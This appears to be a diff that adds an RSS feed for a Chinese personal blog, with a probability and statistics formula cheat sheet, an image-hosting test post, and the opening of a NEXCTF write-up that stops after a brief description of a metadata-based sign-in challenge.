@@ -1,0 +1,2194 @@
+<?xml version="1.0" encoding="UTF-8"?><rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/"><channel><title>Gone_Love</title><description>Moca</description><link>https://blog.gonelove.de/</link><language>en</language><item><title>概率论与数理统计公式整理</title><link>https://blog.gonelove.de/posts/%E6%A6%82%E7%8E%87%E8%AE%BA%E4%B8%8E%E6%95%B0%E7%90%86%E7%BB%9F%E8%AE%A1%E5%85%AC%E5%BC%8F%E6%95%B4%E7%90%86/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/%E6%A6%82%E7%8E%87%E8%AE%BA%E4%B8%8E%E6%95%B0%E7%90%86%E7%BB%9F%E8%AE%A1%E5%85%AC%E5%BC%8F%E6%95%B4%E7%90%86/</guid><description>这是一份整理好的《概率论与数理统计》核心公式合集，涵盖了从基础概率到假设检验的主要内容。</description><pubDate>Mon, 12 Jan 2026 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;这是一份整理好的《概率论与数理统计》核心公式合集，涵盖了从基础概率到假设检验的主要内容。公式采用Markdown和LaTeX格式编写，清晰易读。&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h1&gt;概率论与数理统计公式速查表&lt;/h1&gt;
+&lt;h2&gt;第一部分：随机事件与概率&lt;/h2&gt;
+&lt;h3&gt;1. 基本公式&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;加法公式&lt;/strong&gt;：
+$$P(A \cup B) = P(A) + P(B) - P(AB)$$
+若 $A, B$ 互斥，则 $P(A \cup B) = P(A) + P(B)$。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;减法公式&lt;/strong&gt;：
+$$P(A - B) = P(A) - P(AB)$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;条件概率&lt;/strong&gt;：
+$$P(B|A) = \frac{P(AB)}{P(A)}, \quad P(A) &amp;gt; 0$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;乘法公式&lt;/strong&gt;：
+$$P(AB) = P(A)P(B|A)$$
+$$P(A_1A_2...A_n) = P(A_1)P(A_2|A_1)...P(A_n|A_1...A_{n-1})$$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 全概率公式与贝叶斯公式&lt;/h3&gt;
+&lt;p&gt;设 $B_1, B_2, ..., B_n$ 为样本空间 $\Omega$ 的一个划分，且 $P(B_i) &amp;gt; 0$。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;全概率公式&lt;/strong&gt;：
+$$P(A) = \sum_{i=1}^{n} P(B_i)P(A|B_i)$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;贝叶斯公式&lt;/strong&gt; (逆概率公式)：
+$$P(B_i|A) = \frac{P(B_i)P(A|B_i)}{\sum_{j=1}^{n} P(B_j)P(A|B_j)}$$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;3. 事件的独立性&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;若 $A, B$ 独立，则：
+$$P(AB) = P(A)P(B)$$
+$$P(B|A) = P(B)$$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第二部分：一维随机变量及其分布&lt;/h2&gt;
+&lt;h3&gt;1. 离散型随机变量&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;分布律&lt;/strong&gt;：$P(X=x_k) = p_k, \quad \sum p_k = 1$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;常见分布&lt;/strong&gt;：
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;0-1分布&lt;/strong&gt; $B(1, p)$：$P(X=k) = p^k(1-p)^{1-k}, \quad k=0,1$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;二项分布&lt;/strong&gt; $B(n, p)$：$P(X=k) = C_n^k p^k (1-p)^{n-k}$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;泊松分布&lt;/strong&gt; $P(\lambda)$：$P(X=k) = \frac{\lambda^k}{k!}e^{-\lambda}$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;几何分布&lt;/strong&gt; $G(p)$：$P(X=k) = (1-p)^{k-1}p$ （第 $k$ 次首次成功）&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;超几何分布&lt;/strong&gt; $H(N, M, n)$：$P(X=k) = \frac{C_M^k C_{N-M}^{n-k}}{C_N^n}$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 连续型随机变量&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;概率密度函数 (PDF)&lt;/strong&gt; $f(x)$ 性质：
+$$f(x) \ge 0, \quad \int_{-\infty}^{+\infty} f(x)dx = 1$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;分布函数 (CDF)&lt;/strong&gt; $F(x)$：
+$$F(x) = P(X \le x) = \int_{-\infty}^{x} f(t)dt$$
+$$P(a &amp;lt; X \le b) = F(b) - F(a)$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;常见分布&lt;/strong&gt;：
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;均匀分布&lt;/strong&gt; $U(a, b)$：
+$$f(x) = \begin{cases} \frac{1}{b-a}, &amp;amp; a &amp;lt; x &amp;lt; b \ 0, &amp;amp; \text{其他} \end{cases}$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;指数分布&lt;/strong&gt; $E(\lambda)$：
+$$f(x) = \begin{cases} \lambda e^{-\lambda x}, &amp;amp; x &amp;gt; 0 \ 0, &amp;amp; x \le 0 \end{cases}$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;正态分布&lt;/strong&gt; $N(\mu, \sigma^2)$：
+$$f(x) = \frac{1}{\sqrt{2\pi}\sigma} e^{-\frac{(x-\mu)^2}{2\sigma^2}}$$
+标准正态分布 $\Phi(x)$ 对应 $N(0, 1)$。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第三部分：多维随机变量&lt;/h2&gt;
+&lt;h3&gt;1. 边缘分布&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;离散型&lt;/strong&gt;：
+$$P(X=x_i) = \sum_{j} P(X=x_i, Y=y_j)$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;连续型&lt;/strong&gt;：
+$$f_X(x) = \int_{-\infty}^{+\infty} f(x, y) dy$$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 独立性&lt;/h3&gt;
+&lt;p&gt;$$F(x, y) = F_X(x)F_Y(y)$$&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;连续型充要条件：$f(x, y) = f_X(x)f_Y(y)$&lt;/li&gt;
+&lt;li&gt;离散型充要条件：$P(X=x_i, Y=y_j) = P(X=x_i)P(Y=y_j)$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;3. 卷积公式 (两个独立变量之和 Z=X+Y)&lt;/h3&gt;
+&lt;p&gt;$$f_Z(z) = \int_{-\infty}^{+\infty} f_X(x)f_Y(z-x)dx$$&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;正态可加性&lt;/strong&gt;：若 $X \sim N(\mu_1, \sigma_1^2), Y \sim N(\mu_2, \sigma_2^2)$ 且独立，则 $X+Y \sim N(\mu_1+\mu_2, \sigma_1^2+\sigma_2^2)$。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第四部分：数字特征&lt;/h2&gt;
+&lt;h3&gt;1. 数学期望 $E(X)$&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;定义&lt;/strong&gt;：
+&lt;ul&gt;
+&lt;li&gt;离散：$E(X) = \sum x_k p_k$&lt;/li&gt;
+&lt;li&gt;连续：$E(X) = \int_{-\infty}^{+\infty} x f(x) dx$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;性质&lt;/strong&gt;：
+&lt;ul&gt;
+&lt;li&gt;$E(C) = C$&lt;/li&gt;
+&lt;li&gt;$E(aX + b) = aE(X) + b$&lt;/li&gt;
+&lt;li&gt;$E(X + Y) = E(X) + E(Y)$&lt;/li&gt;
+&lt;li&gt;若 $X, Y$ 独立，则 $E(XY) = E(X)E(Y)$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 方差 $D(X)$ 或 $Var(X)$&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;定义&lt;/strong&gt;：
+$$D(X) = E[(X - E(X))^2] = E(X^2) - [E(X)]^2$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;性质&lt;/strong&gt;：
+&lt;ul&gt;
+&lt;li&gt;$D(C) = 0$&lt;/li&gt;
+&lt;li&gt;$D(aX + b) = a^2 D(X)$&lt;/li&gt;
+&lt;li&gt;若 $X, Y$ 独立，则 $D(X \pm Y) = D(X) + D(Y)$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;3. 常见分布的期望与方差表&lt;/h3&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;分布&lt;/th&gt;
+&lt;th&gt;记号&lt;/th&gt;
+&lt;th&gt;期望 $E(X)$&lt;/th&gt;
+&lt;th&gt;方差 $D(X)$&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;0-1分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$B(1, p)$&lt;/td&gt;
+&lt;td&gt;$p$&lt;/td&gt;
+&lt;td&gt;$p(1-p)$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;二项分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$B(n, p)$&lt;/td&gt;
+&lt;td&gt;$np$&lt;/td&gt;
+&lt;td&gt;$np(1-p)$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;泊松分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$P(\lambda)$&lt;/td&gt;
+&lt;td&gt;$\lambda$&lt;/td&gt;
+&lt;td&gt;$\lambda$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;几何分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$G(p)$&lt;/td&gt;
+&lt;td&gt;$1/p$&lt;/td&gt;
+&lt;td&gt;$(1-p)/p^2$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;均匀分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$U(a, b)$&lt;/td&gt;
+&lt;td&gt;$\frac{a+b}{2}$&lt;/td&gt;
+&lt;td&gt;$\frac{(b-a)^2}{12}$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;指数分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$E(\lambda)$&lt;/td&gt;
+&lt;td&gt;$1/\lambda$&lt;/td&gt;
+&lt;td&gt;$1/\lambda^2$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;正态分布&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$N(\mu, \sigma^2)$&lt;/td&gt;
+&lt;td&gt;$\mu$&lt;/td&gt;
+&lt;td&gt;$\sigma^2$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;h3&gt;4. 协方差与相关系数&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;协方差&lt;/strong&gt;：
+$$Cov(X, Y) = E[(X-EX)(Y-EY)] = E(XY) - E(X)E(Y)$$
+$$D(X+Y) = D(X) + D(Y) + 2Cov(X, Y)$$&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;相关系数&lt;/strong&gt;：
+$$\rho_{XY} = \frac{Cov(X, Y)}{\sqrt{D(X)}\sqrt{D(Y)}}$$
+$|\rho_{XY}| \le 1$。若 $\rho_{XY} = 0$，称 $X, Y$ &lt;strong&gt;不相关&lt;/strong&gt;（注意：独立必不相关，不相关不一定独立，正态分布除外）。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第五部分：大数定律与中心极限定理&lt;/h2&gt;
+&lt;h3&gt;1. 切比雪夫不等式&lt;/h3&gt;
+&lt;p&gt;设 $E(X)=\mu, D(X)=\sigma^2$，则对于任意 $\epsilon &amp;gt; 0$：
+$$P{|X - \mu| \ge \epsilon} \le \frac{\sigma^2}{\epsilon^2}$$&lt;/p&gt;
+&lt;h3&gt;2. 中心极限定理 (CLT)&lt;/h3&gt;
+&lt;p&gt;设 $X_1, ..., X_n$ 独立同分布(i.i.d.)，且 $E(X_i)=\mu, D(X_i)=\sigma^2$。当 $n$ 充分大时：
+$$\frac{\sum_{i=1}^n X_i - n\mu}{\sqrt{n}\sigma} \sim N(0, 1)$$&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第六部分：数理统计基础&lt;/h2&gt;
+&lt;h3&gt;1. 统计量&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;样本均值&lt;/strong&gt;：$\bar{X} = \frac{1}{n}\sum_{i=1}^n X_i$
+&lt;ul&gt;
+&lt;li&gt;性质：$E(\bar{X}) = \mu, \quad D(\bar{X}) = \frac{\sigma^2}{n}$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;样本方差&lt;/strong&gt; (无偏)：$S^2 = \frac{1}{n-1}\sum_{i=1}^n (X_i - \bar{X})^2$
+&lt;ul&gt;
+&lt;li&gt;性质：$E(S^2) = \sigma^2$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;样本k阶原点矩&lt;/strong&gt;：$A_k = \frac{1}{n}\sum X_i^k$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 三大抽样分布&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;$\chi^2$ 分布&lt;/strong&gt;：设 $X_i \sim N(0,1)$ 独立，则 $\sum_{i=1}^n X_i^2 \sim \chi^2(n)$。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;$t$ 分布&lt;/strong&gt;：设 $X \sim N(0,1), Y \sim \chi^2(n)$ 且独立，则 $\frac{X}{\sqrt{Y/n}} \sim t(n)$。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;$F$ 分布&lt;/strong&gt;：设 $U \sim \chi^2(n_1), V \sim \chi^2(n_2)$ 且独立，则 $\frac{U/n_1}{V/n_2} \sim F(n_1, n_2)$。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;3. 正态总体的抽样性质 (重要)&lt;/h3&gt;
+&lt;p&gt;设总体 $X \sim N(\mu, \sigma^2)$：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;$\bar{X} \sim N(\mu, \sigma^2/n)$&lt;/li&gt;
+&lt;li&gt;$\frac{(n-1)S^2}{\sigma^2} \sim \chi^2(n-1)$&lt;/li&gt;
+&lt;li&gt;$\bar{X}$ 与 $S^2$ 相互独立&lt;/li&gt;
+&lt;li&gt;$\frac{\bar{X} - \mu}{S/\sqrt{n}} \sim t(n-1)$ （用于未知 $\sigma^2$ 时估计 $\mu$）&lt;/li&gt;
+&lt;/ol&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第七部分：参数估计&lt;/h2&gt;
+&lt;h3&gt;1. 矩估计法&lt;/h3&gt;
+&lt;p&gt;令样本矩等于总体矩：
+$$A_k = E(X^k)$$
+即 $\frac{1}{n}\sum_{i=1}^n X_i^k = E(X^k(\theta))$，解方程组得 $\hat{\theta}$。&lt;/p&gt;
+&lt;h3&gt;2. 极大似然估计法 (MLE)&lt;/h3&gt;
+&lt;ol&gt;
+&lt;li&gt;写出似然函数：
+&lt;ul&gt;
+&lt;li&gt;离散型：$L(\theta) = \prod_{i=1}^n P(X_i=x_i; \theta)$&lt;/li&gt;
+&lt;li&gt;连续型：$L(\theta) = \prod_{i=1}^n f(x_i; \theta)$&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;取对数：$\ln L(\theta)$&lt;/li&gt;
+&lt;li&gt;求导并令为0：$\frac{d}{d\theta} \ln L(\theta) = 0$&lt;/li&gt;
+&lt;li&gt;解出 $\hat{\theta}$。&lt;/li&gt;
+&lt;/ol&gt;
+&lt;hr /&gt;
+&lt;h2&gt;第八部分：假设检验 (单个正态总体)&lt;/h2&gt;
+&lt;p&gt;&lt;strong&gt;检验步骤&lt;/strong&gt;：提出原假设 $H_0$ -&amp;gt; 构造统计量 -&amp;gt; 确定拒绝域。&lt;/p&gt;
+&lt;h3&gt;1. 均值 $\mu$ 的检验 ($\alpha$ 为显著性水平)&lt;/h3&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;情况&lt;/th&gt;
+&lt;th&gt;已知条件&lt;/th&gt;
+&lt;th&gt;检验统计量&lt;/th&gt;
+&lt;th&gt;拒绝域 ($H_0: \mu = \mu_0$)&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;Z检验&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$\sigma^2$ 已知&lt;/td&gt;
+&lt;td&gt;$Z = \frac{\bar{X}-\mu_0}{\sigma/\sqrt{n}}$&lt;/td&gt;
+&lt;td&gt;$|Z| &amp;gt; z_{\alpha/2}$ (双侧)&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;t检验&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$\sigma^2$ 未知&lt;/td&gt;
+&lt;td&gt;$T = \frac{\bar{X}-\mu_0}{S/\sqrt{n}}$&lt;/td&gt;
+&lt;td&gt;$|T| &amp;gt; t_{\alpha/2}(n-1)$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;h3&gt;2. 方差 $\sigma^2$ 的检验&lt;/h3&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;情况&lt;/th&gt;
+&lt;th&gt;已知条件&lt;/th&gt;
+&lt;th&gt;检验统计量&lt;/th&gt;
+&lt;th&gt;拒绝域 ($H_0: \sigma^2 = \sigma_0^2$)&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;$\chi^2$检验&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;$\mu$ 未知&lt;/td&gt;
+&lt;td&gt;$\chi^2 = \frac{(n-1)S^2}{\sigma_0^2}$&lt;/td&gt;
+&lt;td&gt;$\chi^2 &amp;gt; \chi^2_{1-\alpha/2}(n-1)$ 或 $&amp;lt; \chi^2_{\alpha/2}(n-1)$&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+</content:encoded></item><item><title>图床测试</title><link>https://blog.gonelove.de/posts/%E5%9B%BE%E5%BA%8A%E6%B5%8B%E8%AF%95/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/%E5%9B%BE%E5%BA%8A%E6%B5%8B%E8%AF%95/</guid><description>测试图床服务的图片加载和展示效果</description><pubDate>Sun, 14 Dec 2025 00:00:00 GMT</pubDate><content:encoded>&lt;h2&gt;图床服务测试&lt;/h2&gt;
+&lt;p&gt;本文用于测试各类图床服务的图片加载速度、稳定性以及在博客中的显示效果。通过实际测试，可以评估不同图床的可用性和性能表现。&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;测试图片展示&lt;/h2&gt;
+&lt;h3&gt;测试图片 1&lt;/h3&gt;
+&lt;p&gt;这是第一张测试图片，用于验证图床的基本功能和图片加载效果。&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea86d436a5.png&quot; alt=&quot;测试图片1&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;图片说明：PNG 格式图片加载测试。&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h3&gt;测试图片 2&lt;/h3&gt;
+&lt;p&gt;第二张测试图片，用于检测多图加载时的性能表现。&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea44d246f2.jpg&quot; alt=&quot;测试图片2&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;图片说明：JPG 格式图片加载测试。&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h3&gt;测试图片 3&lt;/h3&gt;
+&lt;p&gt;第三张测试图片，验证图床在连续加载场景下的稳定性。&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea8575903f.jpg&quot; alt=&quot;测试图片3&quot; /&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;连续图片加载测试&lt;/h2&gt;
+&lt;p&gt;以下是多张图片的连续展示，用于测试图床在大量图片场景下的加载性能。&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea5542d7cb.jpg&quot; alt=&quot;图片4&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea8535f146.jpg&quot; alt=&quot;图片5&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea5615756a.jpg&quot; alt=&quot;图片6&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea84ad55e3.png&quot; alt=&quot;图片7&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea84747f67.png&quot; alt=&quot;图片8&quot; /&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;图片画廊展示&lt;/h2&gt;
+&lt;p&gt;下面是更多测试图片的画廊展示：&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea84217134.png&quot; alt=&quot;图片9&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea83b0fbba.png&quot; alt=&quot;图片10&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea57d6c9ca.jpg&quot; alt=&quot;图片11&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea81a107f6.jpg&quot; alt=&quot;图片12&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea3b87d61f.jpg&quot; alt=&quot;图片13&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea802122ff.png&quot; alt=&quot;图片14&quot; /&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;高清图片测试&lt;/h2&gt;
+&lt;p&gt;测试高分辨率图片的加载效果：&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7f550ac8.jpg&quot; alt=&quot;高清图片1&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7f326e21.png&quot; alt=&quot;高清图片2&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7f07b214.jpg&quot; alt=&quot;高清图片3&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea5666a333.jpg&quot; alt=&quot;高清图片4&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea5646f891.jpg&quot; alt=&quot;高清图片5&quot; /&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;混合格式测试&lt;/h2&gt;
+&lt;p&gt;测试不同格式图片的混合加载：&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7e7ea898.png&quot; alt=&quot;混合格式1&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7deb71af.png&quot; alt=&quot;混合格式2&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7ce9d15b.png&quot; alt=&quot;混合格式3&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7c82df70.png&quot; alt=&quot;混合格式4&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7c1d4adb.jpg&quot; alt=&quot;混合格式5&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7bdc5e7f.png&quot; alt=&quot;混合格式6&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7b1101a2.png&quot; alt=&quot;混合格式7&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;https://img.kawwaii.de/i/2025/12/14/693ea7a48ec2f.png&quot; alt=&quot;混合格式8&quot; /&gt;&lt;/p&gt;
+&lt;hr /&gt;
+&lt;h2&gt;测试要点&lt;/h2&gt;
+&lt;p&gt;在使用图床服务时，需要关注以下几个方面：&lt;/p&gt;
+&lt;h3&gt;1. 加载速度&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;图片是否能够快速加载&lt;/li&gt;
+&lt;li&gt;不同网络环境下的表现&lt;/li&gt;
+&lt;li&gt;CDN 加速效果&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;2. 稳定性&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;图片链接是否长期有效&lt;/li&gt;
+&lt;li&gt;服务器是否稳定可靠&lt;/li&gt;
+&lt;li&gt;是否有访问限制&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;3. 图片质量&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;原图是否被压缩&lt;/li&gt;
+&lt;li&gt;分辨率是否保持&lt;/li&gt;
+&lt;li&gt;色彩还原度&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;4. 使用体验&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;上传是否便捷&lt;/li&gt;
+&lt;li&gt;管理是否方便&lt;/li&gt;
+&lt;li&gt;是否支持批量操作&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;h2&gt;测试总结&lt;/h2&gt;
+&lt;p&gt;通过以上测试，可以全面评估图床服务的各项指标，为选择合适的图床方案提供参考依据。&lt;/p&gt;
+&lt;h3&gt;备注&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;测试图片请使用不同格式（JPG、PNG、WebP 等）&lt;/li&gt;
+&lt;li&gt;建议测试不同尺寸的图片&lt;/li&gt;
+&lt;li&gt;可以记录每张图片的加载时间&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;p&gt;&lt;strong&gt;更新时间：&lt;/strong&gt; 2025-12-14&lt;/p&gt;
+</content:encoded></item><item><title>NEXCTF部分赛题复盘</title><link>https://blog.gonelove.de/posts/nexctf%E9%83%A8%E5%88%86%E8%B5%9B%E9%A2%98%E5%A4%8D%E7%9B%98/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/nexctf%E9%83%A8%E5%88%86%E8%B5%9B%E9%A2%98%E5%A4%8D%E7%9B%98/</guid><description>对NEXCTF比赛中部分赛题的详细解析与复盘总结</description><pubDate>Mon, 20 Oct 2025 00:00:00 GMT</pubDate><content:encoded>&lt;h3&gt;&lt;strong&gt;NEXCTF 赛题解析与复盘&lt;/strong&gt;&lt;/h3&gt;
+&lt;h4&gt;&lt;strong&gt;1. 签到题：初见端倪&lt;/strong&gt;&lt;/h4&gt;
+&lt;p&gt;此题作为热身，解法直截了当。Flag被嵌入在文件的元数据中，通过检视文件的属性详细信息即可发现。&lt;/p&gt;
+&lt;h4&gt;&lt;strong&gt;2. 兽言兽语：异星密码学&lt;/strong&gt;&lt;/h4&gt;
